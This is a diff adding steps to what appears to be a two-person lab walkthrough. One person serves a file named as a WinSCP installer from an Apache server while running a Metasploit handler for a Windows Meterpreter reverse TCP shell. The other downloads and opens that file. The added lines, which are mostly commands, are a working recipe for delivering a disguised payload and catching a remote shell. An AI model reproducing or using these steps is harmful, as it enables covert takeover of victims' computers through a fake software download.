@@ -23,6 +23,20 @@ Person 2: sudo service apache2 start
 
 Person 2: sudo service apache2 status
 
+Person 2: 
+msfconsole
+use exploit/multi/handler 
+set PAYLOAD windows/meterpreter/reverse_tcp 
+set LHOST X.X.X.X
+set LPORT 8080
+exploit
+
+Person 1: go to http://X.X.X.X/WinSCP-3.8.5.exe
+
+Person 1: open the download
+
+[Guide](https://docs.google.com/document/d/1H-UP20kA2V46aPtNbcMP4iHkW8g5_876y2nYlzmh-0w/edit#)
+
 
 
 
